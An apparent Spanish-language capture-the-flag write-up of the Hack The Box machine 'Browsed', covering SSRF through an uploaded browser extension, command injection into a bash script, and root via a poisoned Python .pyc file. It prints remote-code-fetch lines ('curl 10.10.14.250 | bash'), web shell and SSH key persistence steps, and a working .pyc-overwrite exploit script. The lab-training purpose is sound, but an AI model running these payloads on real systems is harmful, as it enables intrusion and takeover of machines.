@@ -1,0 +1,317 @@
+<!doctype html>
+<html lang="es">
+<head><base href="../../">
+<meta charset="utf-8">
+<meta name="viewport" content="width=device-width, initial-scale=1">
+<title>Browsed - n30xsec</title>
+<link rel="icon" type="image/svg+xml" href="assets/icons/n30xsec.svg?v=2">
+<meta name="robots" content="noindex">
+<meta name="description" content="Browsed, una máquina medium de Hack The Box con SSRF, RCE, Privilege Escalation.">
+<script src="js/theme.js"></script>
+<link rel="stylesheet" href="css/journal.css">
+<script type="module" src="js/journal.js"></script>
+</head>
+<body data-page="writeup">
+  <article class="report" lang="es" data-original-language="es">
+    <a class="back" href="writeups/">Writeups</a>
+    <div class="writeup-header">
+          <div class="writeup-title-container">
+            <div>
+              <h1 class="writeup-title">Browsed</h1>
+
+              <div class="writeup-meta">
+                <div class="meta-item">
+                  <svg viewBox="0 0 24 24">
+                    <rect
+                      x="3"
+                      y="4"
+                      width="18"
+                      height="18"
+                      rx="2"
+                      ry="2"
+                    ></rect>
+                    <line x1="16" y1="2" x2="16" y2="6"></line>
+                    <line x1="8" y1="2" x2="8" y2="6"></line>
+                    <line x1="3" y1="10" x2="21" y2="10"></line>
+                  </svg>
+                  <time datetime="2026-01-10">10 de enero de 2026</time>
+                </div>
+
+                <div class="meta-item">
+                  <svg viewBox="0 0 24 24">
+                    <circle cx="12" cy="12" r="10"></circle>
+                    <polyline points="12 6 12 12 16 14"></polyline>
+                  </svg>
+                  <span>20 min de lectura</span>
+                </div>
+
+                <div class="meta-item">
+                  <span class="difficulty medium">Medium</span>
+                </div>
+
+                <div class="meta-item">
+                  <img src="assets/icons/htb-icon.svg" alt="Hack The Box" />
+                  <span>Hack The Box</span>
+                </div>
+              </div>
+
+              <div class="writeup-tags">
+                <span class="writeup-tag">Linux</span>
+                <span class="writeup-tag">SSRF</span>
+                <span class="writeup-tag">RCE</span>
+                <span class="writeup-tag">Privilege Escalation</span>
+              </div>
+            </div>
+
+            <img
+              src="assets/images/writeups/browsed/browsed.png"
+              alt="Browsed"
+              class="machine-logo"
+            />
+          </div>
+        </div>
+
+        <!-- Contenido del Write-up -->
+        <div class="writeup-content">
+          <figure class="writeup-image"><img src="assets/images/writeups/browsed/01.png" alt="Host discovery disabled (-Pn). All addresses will be marked 'up' and scan times may be slo" width="1060" height="484" loading="lazy" decoding="async"></figure>
+          <figure class="writeup-image"><img src="assets/images/writeups/browsed/02.png" alt="22/tcp open ssh OpenSSH 9.6p1 Ubuntu 3ubuntul3.14 (Ubuntu Linux; protocol 2.0)" width="1030" height="413" loading="lazy" decoding="async"></figure>
+          <figure class="writeup-image"><img src="assets/images/writeups/browsed/03.png" alt="http://10.129.4.117 200 0K CountryRESERVEDZZ, HTML5, HTTPServerUbuntu Linuxnginx/" width="1773" height="150" loading="lazy" decoding="async"></figure>
+          <figure class="writeup-image"><img src="assets/images/writeups/browsed/04.png" alt="d « G O R Noseguro http://10.129.4.117 R gn e &amp; 7 =" width="1910" height="987" loading="lazy" decoding="async"></figure>
+          <p>Subir extension?</p>
+          <figure class="writeup-image"><img src="assets/images/writeups/browsed/05.png" alt="chrome version 134 based extension with us, and" width="461" height="84" loading="lazy" decoding="async"></figure>
+          <figure class="writeup-image"><img src="assets/images/writeups/browsed/06.png" alt="zip format. Make sure your files are directly inside" width="514" height="249" loading="lazy" decoding="async"></figure>
+          <p>En formato zip?</p>
+          <figure class="writeup-image"><img src="assets/images/writeups/browsed/07.png" alt="fonts to your choosing," width="1112" height="627" loading="lazy" decoding="async"></figure>
+          <p>Tenemos unos ejemplos, vamos a descargarlos y analizarlos</p>
+          <figure class="writeup-image"><img src="assets/images/writeups/browsed/08.png" alt="Files must be directly inside the archive, not in a folder." width="843" height="619" loading="lazy" decoding="async"></figure>
+          <p>El hecho de que sea chromium based nos hace pensar en Electron.js</p>
+          <figure class="writeup-image"><img src="assets/images/writeups/browsed/09.png" alt=". lordvortex lordvortex 1.9 KB Sat Jan 10 21:22:41 2026 }) fontify.zip" width="1055" height="594" loading="lazy" decoding="async"></figure>
+          <figure class="writeup-image"><img src="assets/images/writeups/browsed/10.png" alt="// const replacementImageUrl = Your favourite image here" width="1671" height="747" loading="lazy" decoding="async"></figure>
+          <figure class="writeup-image"><img src="assets/images/writeups/browsed/11.png" alt="3461:3461:0111/023027.268740:VERBOSE1:chrome_crash_reporter_client.cc(182) GetCollectSta" width="1668" height="675" loading="lazy" decoding="async"></figure>
+          <p>Cada zip que descargamos lo subimos como prueba y todos nos arrojan algo similar</p>
+          <figure class="writeup-image"><img src="assets/images/writeups/browsed/12.png" alt="3653:3653:0111/023230.884920: VERBOSE1: chrome_crash_reporter_client.cc(182) GetCollectS" width="1627" height="483" loading="lazy" decoding="async"></figure>
+          <p>Por lo que pude investigar, esto suena a "Chrome for Testing"</p>
+          <figure class="writeup-image"><img src="assets/images/writeups/browsed/13.png" alt="ModolA Todo Imagenes Videos Noticias Videoscortos Libros Mas ~  Hemamient" width="764" height="449" loading="lazy" decoding="async"></figure>
+          <figure class="writeup-image"><img src="assets/images/writeups/browsed/14.png" alt="4 jul 2025 — Esta vulnerabilidad, registrada como CVE-2025-6554, afecta al motor de JavaSc" width="780" height="402" loading="lazy" decoding="async"></figure>
+          <p>Hay unos cuantos CVE que podríamos revisar</p>
+          <figure class="writeup-image"><img src="assets/images/writeups/browsed/15.png" alt="that could allow remote attackers to run arbitrary code and potentially gain full system c" width="984" height="282" loading="lazy" decoding="async"></figure>
+          <p>Podemos tratar</p>
+          <p>Ok</p>
+          <p>Tenemos un SSRF</p>
+          <figure class="writeup-image"><img src="assets/images/writeups/browsed/16.png" alt="10.129.4.117 - - 10/Jan/2026 23:56:43 code 404, message File not found" width="877" height="177" loading="lazy" decoding="async"></figure>
+          <p>En nuestro js pusimos lo siguiente</p>
+          <figure class="writeup-image"><img src="assets/images/writeups/browsed/17.png" alt="root root 98 B Sat Jan 10 23:5" width="840" height="807" loading="lazy" decoding="async"></figure>
+          <figure class="writeup-image"><img src="assets/images/writeups/browsed/18.png" alt="4574:4574:0111/045644.369164: INFO:CONSOLE(13) Fetch executed to: http://10.10.14.250/e" width="1459" height="183" loading="lazy" decoding="async"></figure>
+          <figure class="writeup-image"><img src="assets/images/writeups/browsed/19.png" alt="4742:4759:0111/050110.251778:VERBOSE1:network_delegate.cc(37) NetworkDelegate::NotifyBef" width="1562" height="147" loading="lazy" decoding="async"></figure>
+          <p>Tenemos un dominio</p>
+          <figure class="writeup-image"><img src="assets/images/writeups/browsed/20.png" alt="Un servicio de Git autoalojado y sin complicaciones" width="1919" height="930" loading="lazy" decoding="async"></figure>
+          <p>Nos redirige a un gitea</p>
+          <p>Interesante</p>
+          <figure class="writeup-image"><img src="assets/images/writeups/browsed/21.png" alt="‘Your ROOT_URL in app.ini is *http://browsedinternals.htb:3000/, it's unlikely matching t" width="1064" height="649" loading="lazy" decoding="async"></figure>
+          <p>}</p>
+          <p>Podemos registrarnos</p>
+          <figure class="writeup-image"><img src="assets/images/writeups/browsed/22.png" alt="Requests  Hitos  Explorar" width="1523" height="377" loading="lazy" decoding="async"></figure>
+          <figure class="writeup-image"><img src="assets/images/writeups/browsed/23.png" alt="B data_backup_20250317_121551.tar.gz First commit ! hace 5 meses" width="1906" height="389" loading="lazy" decoding="async"></figure>
+          <p>Solo debemos descubrir dónde se ejecuta esta aplicación</p>
+          <p>Podemos buscar por subdominios</p>
+          <figure class="writeup-image"><img src="assets/images/writeups/browsed/24.png" alt="# Run bash script with the input as an argument (NO shell)" width="797" height="163" loading="lazy" decoding="async"></figure>
+          <p>Ok, esto es muy interesante, aunque no se está ejecutando como shell=true</p>
+          <figure class="writeup-image"><img src="assets/images/writeups/browsed/25.png" alt="# The webapp should only be accessible through localhost" width="738" height="111" loading="lazy" decoding="async"></figure>
+          <p>Podríamos ver si podemos acceder</p>
+          <figure class="writeup-image"><img src="assets/images/writeups/browsed/26.png" alt="ROUTINE_LOG=/home/larry/markdownPreview/log/routine.log" width="887" height="896" loading="lazy" decoding="async"></figure>
+          <p>Podíamos revisar qué hace routines.sh para ver si existe una manera de inyectar un comando</p>
+          <figure class="writeup-image"><img src="assets/images/writeups/browsed/27.png" alt="log_action Routine 0: Temporary files cleaned.”" width="829" height="660" loading="lazy" decoding="async"></figure>
+          <p>Entonces, para validar que podríamos tener un RCE, vamos a crearnos un archivo .py que simule la función de la wea esa</p>
+          <figure class="writeup-image"><img src="assets/images/writeups/browsed/28.png" alt="@ &amp;/home/lordvortex/Academy/HTB/maquina/content/ma" width="612" height="282" loading="lazy" decoding="async"></figure>
+          <p>Ok, si nos damos cuenta, en routines.sh se hace la comparación de lo que ingresemos, y el hecho de usar el -eq es lo peligroso, como ya hemos visto en otras ocasiones</p>
+          <figure class="writeup-image"><img src="assets/images/writeups/browsed/29.png" alt="./routines.sh: 1{nea 12: PING 192.168.1.16 (192.168.1.16) 56(84) bytes of data." width="1383" height="360" loading="lazy" decoding="async"></figure>
+          <p>Tenemos ejecución de comandos</p>
+          <p>Ahora faltaría poder explotarlo</p>
+          <p>Entonces, a través del SSRF podríamos ver si logramos acceder al puerto 5000 localmente</p>
+          <figure class="writeup-image"><img src="assets/images/writeups/browsed/30.png" alt="1 var domain = 'http://localhost:5000/$" width="787" height="310" loading="lazy" decoding="async"></figure>
+          <p>Ok, ese no funcionó porque dice que no sabe lo que es XMLHttpRequest, pero de antes habíamos visto que sí existe fetch, por lo que vamos a tratar con ese</p>
+          <figure class="writeup-image"><img src="assets/images/writeups/browsed/31.png" alt="const rl = await fetch(http://localhost:5000/);" width="884" height="359" loading="lazy" decoding="async"></figure>
+          <figure class="writeup-image"><img src="assets/images/writeups/browsed/32.png" alt="&lt;redacted&gt; jgwI j48L3R1eHRhcmVhPjxic jAKICAGICAGICABaWSwdXQgdHIwZTO" width="1919" height="206" loading="lazy" decoding="async"></figure>
+          <p>Y vemos que sí tenemos respuesta</p>
+          <figure class="writeup-image"><img src="assets/images/writeups/browsed/33.png" alt=" echo &lt;redacted&gt; 1d2VyPCIOMTAKICAGIDXb3ItIGF &lt;redacted&gt;" width="1882" height="318" loading="lazy" decoding="async"></figure>
+          <p>Y efectivamente, es lo que vimos en el app.py</p>
+          <p>Ahora, podemos tratar de realizar el arbitrary command execution</p>
+          <figure class="writeup-image"><img src="assets/images/writeups/browsed/34.png" alt="2 const ri1 = await fetch(http://localhost:5000/routines/c$(ping -c 1 10.10.14.250));%" width="1008" height="227" loading="lazy" decoding="async"></figure>
+          <figure class="writeup-image"><img src="assets/images/writeups/browsed/35.png" alt=" zip -r extension.zip background.js manifest.json popup.html" width="1050" height="706" loading="lazy" decoding="async"></figure>
+          <p>Y tenemos el RCE</p>
+          <p>Entonces, para entablarnos la reverse shell, vamos a realizar lo siguiente</p>
+          <figure class="writeup-image"><img src="assets/images/writeups/browsed/36.png" alt="2 const rl1 = await fetch(http://localhost:5000/routines/c$(curl 10.10.14.250  bash))" width="1097" height="156" loading="lazy" decoding="async"></figure>
+          <figure class="writeup-image"><img src="assets/images/writeups/browsed/37.png" alt="Serving HTTP on 0.0.0.0 port 80 (http://0.0.0.0:80/) ..." width="933" height="796" loading="lazy" decoding="async"></figure>
+          <p>Estamos dentro</p>
+          <figure class="writeup-image"><img src="assets/images/writeups/browsed/38.png" alt="env_reset, mail_badpass, secure_path=/usr/local/sbin\:/usr/local/t" width="737" height="243" loading="lazy" decoding="async"></figure>
+          <p>Curioso</p>
+          <p>Vamos a copiarnos la clave id_rsa para poder tener persistencia por cualquier motivo</p>
+          <figure class="writeup-image"><img src="assets/images/writeups/browsed/39.png" alt="ssh-ed25519 &lt;redacted&gt;" width="799" height="285" loading="lazy" decoding="async"></figure>
+          <p>Vamos a transferirnos el archivo que podemos ejecutar como root para analizarlo en nuestro equipo</p>
+          <p>Ok, revisando el script nos damos cuenta que se usa para comprimir carpetas de paquetes, en este caso, de las extensiones que se encuentren en /opt/extensiontool/extensions/</p>
+          <p>Entonces, como se supone que esto podemos ejecutarlo como root, podríamos ver si logramos burlar las validaciones que tiene y realizar un comprimido ya sea de la raíz o de /root</p>
+          <p>Entonces, la primera validación que deberíamos pasar es la siguiente</p>
+          <figure class="writeup-image"><img src="assets/images/writeups/browsed/40.png" alt="print(fX Use one of the following extensions : {os.listdir(EXTENSION_DIR)})" width="926" height="120" loading="lazy" decoding="async"></figure>
+          <p>La extensión que queramos comprimir debe estar bajo el directorio que indicamos</p>
+          <p>Veamos si tenemos permisos de escritura sobre ese directorio, ya que de tener permisos de escritura podríamos tratar de crear un Link simbólico que apunte a /root</p>
+          <figure class="writeup-image"><img src="assets/images/writeups/browsed/41.png" alt="larry@browsed:~$ 1s -la /opt/extensiontool/extensions/" width="638" height="199" loading="lazy" decoding="async"></figure>
+          <p>No tenemos permisos de escritura</p>
+          <p>Nos dimos cuenta que todos tienen permisos de escritura en el directorio raíz de la web principal, por lo que subimos una web sehll y entramos como www-data</p>
+          <figure class="writeup-image"><img src="assets/images/writeups/browsed/42.png" alt="R Nos" width="952" height="70" loading="lazy" decoding="async"></figure>
+          <figure class="writeup-image"><img src="assets/images/writeups/browsed/43.png" alt="-rw-rw-r-- 1 www-data www-data 17128 Mar 6 2022 LICENSE.txt" width="841" height="552" loading="lazy" decoding="async"></figure>
+          <p>Lo de pycache me llama mucho la atención</p>
+          <p>Recordemos que ahí se guardan archivos pyc de scripts que se ejecuten, veamos si existe algo contra eso</p>
+          <figure class="writeup-image"><img src="assets/images/writeups/browsed/44.png" alt="larry@browsed:/opt/extensiontool$ sudo -u root /opt/extensiontool/extension_tool.py" width="950" height="669" loading="lazy" decoding="async"></figure>
+          <p>Cuando ejecutamos el script se crea un .pyc</p>
+          <figure class="writeup-image"><img src="assets/images/writeups/browsed/45.png" alt="larry@browsed: /opt/extensiontool/__pycache__$ watch -n 1 1s -la __pycache__/" width="894" height="313" loading="lazy" decoding="async"></figure>
+          <p>Siempre se vuelve a crear con el mismo nombre</p>
+          <p>Investiguemos más acerca de .pyc y como se relacionan con un script</p>
+          <figure class="writeup-image"><img src="assets/images/writeups/browsed/46.png" alt="A .pyc file is a Python compiled file that contains bytecode, which is a low-" width="758" height="195" loading="lazy" decoding="async"></figure>
+          <p>Básicamente, un .pyc es un archivo byte de un script .py cuando se interpreta</p>
+          <p>Entonces, python crea este archivo y lo reutiliza cada vez que se va a ejecutar el script</p>
+          <p>Tomando como ejemplo el script del que debemos abusar, cuando el script importa 'extension_utils', se crea el .pyc de ese archivo para que la siguientes veces que se vuelva a ejecutar el script no se necesite compilar de nuevo el módulo.</p>
+          <p>Entonces, esto nos da a entender que el script en las siguientes veces no va a leer del .py sino que va a cargar la información del .pyc</p>
+          <p>Entonces, cómo podríamos manipular este archivo para meter un código malicioso</p>
+          <p>Entonces, encontramos este artículo que nos ayudó a entender más esta parte</p>
+          <p>&lt;a href="https://matmul.net/$/pyc.html"&gt;Artículo&lt;/a&gt;</p>
+          <p>Entonces, aquí nos explican que python no recompila el .pyc basado en las siguientes validaciones</p>
+          <figure class="writeup-image"><img src="assets/images/writeups/browsed/47.png" alt="I wondered the criteria for recaching an imported module... and apparently it's" width="802" height="256" loading="lazy" decoding="async"></figure>
+          <figure class="writeup-image"><img src="assets/images/writeups/browsed/48.png" alt="Let's try it. But first here's the breakdown of the format .pyc file format" width="614" height="773" loading="lazy" decoding="async"></figure>
+          <p>Entonces, para que podamos modificar el .pyc y que python no nos recompile el mismo, debemos mantener el mismo valor de magic, timestamp y el size</p>
+          <blockquote><p>Then I set the flags to 0. This is treated as a 32 bit unsigned integer. But only 4 bits hold meaning. "Hash based" is the first bit, "Checked Hash" is the 2nd, "Unchecked Hash" is 3rd and finally "Sized based" as last. Since I'm setting everything to 0, it's gonna be considered no flags. This prevents the hash checks (I didn't check with others).</p></blockquote>
+          <p>Entonces, para lo último El bytecode (las funciones y todo del .py) "is just marshal serialised data, so we compile our new code and serialise it."</p>
+          <figure class="writeup-image"><img src="assets/images/writeups/browsed/49.png" alt=" bytecode = compile(’def hello(): _import_(os).system(id)," width="700" height="169" loading="lazy" decoding="async"></figure>
+          <p>Entonces, el mismo artículo nos da un script para poder manipular el .pyc</p>
+          <pre data-language="python"><code>import marshal 
+import time 
+import sys 
+import dis 
+import struct 
+
+fn = sys.argv[1] 
+f = open(fn, 'rb') 
+magic = f.read(4) print('magic=' + ' '.join([hex(i) for i in bytearray(magic)])) 
+flags = f.read(4) 
+
+fv = int.from_bytes(flags, byteorder='little') &amp; 0xf 
+print(f'hash_based={bool(fv &amp; 0x1)}, checked_hash={bool(fv &amp; 0x2)}, unchecked_hash={bool(fv &amp; 0x4)}, size_based={bool(fv &amp; 0x8)}') 
+timestamp = f.read(8) 
+
+t, s = struct.unpack('&lt;LL', timestamp) 
+
+print('timestamp='+time.strftime('%Y-%m-%d %H:%M:%S', time.localtime(t))) 
+
+code = marshal.load(f) 
+c2 = compile('def hello(): __import__("os").system("id")', "test.py", "exec") 
+code2 = marshal.dumps(c2) 
+
+f.close() 
+
+with open(fn, 'wb') as outfile: 
+	outfile.write(magic + flags + timestamp + code2) 
+	
+print(f"overwritten {fn}")</code></pre>
+          <p>Ok, en este código debemos modificar solo ciertas cosas</p>
+          <p>En esta parte</p>
+          <pre data-language="python"><code>c2 = compile('def hello(): __import__("os").system("id")', "test.py", "exec") </code></pre>
+          <p>Ese es el contenido que tiene el script test.py original, y si nos damos cuenta, estamos modificando el contenido de la función original</p>
+          <figure class="writeup-image"><img src="assets/images/writeups/browsed/50.png" alt="print(hello world!™)" width="267" height="116" loading="lazy" decoding="async"></figure>
+          <p>Por uno que nos ejecute un comando</p>
+          <p>Pero, en nuestro caso, el script que genera el .pyc (extension_utils) tiene dos funciones</p>
+          <pre data-language="python"><code>import os
+import json
+import subprocess
+import shutil
+from jsonschema import validate, ValidationError
+
+# Simple manifest schema that we'll validate
+MANIFEST_SCHEMA = {
+    "type": "object",
+    "properties": {
+        "manifest_version": {"type": "number"},
+        "name": {"type": "string"},
+        "version": {"type": "string"},
+        "permissions": {"type": "array", "items": {"type": "string"}},
+    },
+    "required": ["manifest_version", "name", "version"]
+}
+
+# --- Manifest validate ---
+def validate_manifest(path):
+    with open(path, 'r', encoding='utf-8') as f:
+        data = json.load(f)
+    try:
+        validate(instance=data, schema=MANIFEST_SCHEMA)
+        print("[+] Manifest is valid.")
+        return data
+    except ValidationError as e:
+        print("[x] Manifest validation error:")
+        print(e.message)
+        exit(1)
+
+# --- Clean Temporary Files ---
+def clean_temp_files(extension_dir):
+    """
+    Clean up temporary files or unnecessary directories after packaging
+    """
+    temp_dir = '/opt/extensiontool/temp'
+    if os.path.exists(temp_dir):
+        shutil.rmtree(temp_dir)
+        print(f"[+] Cleaned up temporary directory {temp_dir}")
+    else:
+        print("[+] No temporary files to clean.")
+    exit(0)</code></pre>
+          <p>Entonces, esas dos funciones debemos poner en el bytecode del exploit</p>
+          <pre data-language="python"><code>import marshal
+import time
+import sys
+import struct
+
+fn = sys.argv[1]
+f = open(fn, 'rb')
+
+magic = f.read(4)
+print('magic=' + ' '.join([hex(i) for i in bytearray(magic)]))
+
+flags = f.read(4)
+fv = int.from_bytes(flags, byteorder='little') &amp; 0xf
+print(f'hash_based={bool(fv &amp; 0x1)}, checked_hash={bool(fv &amp; 0x2)}, unchecked_hash={bool(fv &amp; 0x4)}, size_based={bool(fv &amp; 0x8)}')
+
+timestamp = f.read(8)
+t, s = struct.unpack('&lt;LL', timestamp)
+print('timestamp='+time.strftime('%Y-%m-%d %H:%M:%S', time.localtime(t)))
+
+code = marshal.load(f)
+f.close()
+
+# Compila AMBAS funciones en un solo bloque de código
+malicious_code = '''
+def validate_manifest():
+    __import__("os").system("curl 10.10.14.250 | bash")
+
+def clean_temp_files():
+    __import__("os").system("curl 10.10.14.250 | bash")
+'''
+
+c2 = compile(malicious_code, "extension_utils.py", "exec")
+code2 = marshal.dumps(c2)
+
+with open(fn, 'wb') as outfile:
+    outfile.write(magic + flags + timestamp + code2)
+
+print(f"overwritten {fn}")</code></pre>
+          <p>Entonces, para poder sobrescribir el .pyc debemos hacer lo siguiente</p>
+          <p>1. Ejecutamos el script original, esto nos generaría el .pyc en \_\_pycache__ 2. Como ese .pyc se genera solo con permisos de root, lo copiamos y borramos el original 3. Ahora, ejecutamos el exploit pasándole el nuevo .pyc como argumento 4. Este nos va a generar un .pyc con el nombre del archivo copiado 5. Le cambiamos el nombre al archivo como era original 6. Ejecutamos el extensions_tools.py como root</p>
+          <p>Y ya</p>
+          <figure class="writeup-image"><img src="assets/images/writeups/browsed/51.png" alt="larry@browsed: /opt/extensiontool$ sudo -u root /opt/extensiontool/extension_tool.py --ext" width="1088" height="711" loading="lazy" decoding="async"></figure>
+          <p>En /tmp/exp está todo lo que debíamos ejecutar, en el orden que debemos ejecutar</p>
+          <pre data-language="bash"><code>cp extension_utils.cpython-312.pyc extension_utils.cpython-3121.pyc 
+python3 exploit.py extension_utils.cpython-3121.pyc
+rm extension_utils.cpython-312.pyc 
+mv extension_utils.cpython-3121.pyc extension_utils.cpython-312.pyc </code></pre>
+          <figure class="writeup-image"><img src="assets/images/writeups/browsed/52.png" alt="10.129.5.44 - - 11/an/2026 21:02:45 “GET / HTTP/1.1 200 -" width="866" height="691" loading="lazy" decoding="async"></figure>
+          <p>Somos root</p>
+        </div>
+  </article>
+</body>
+</html>
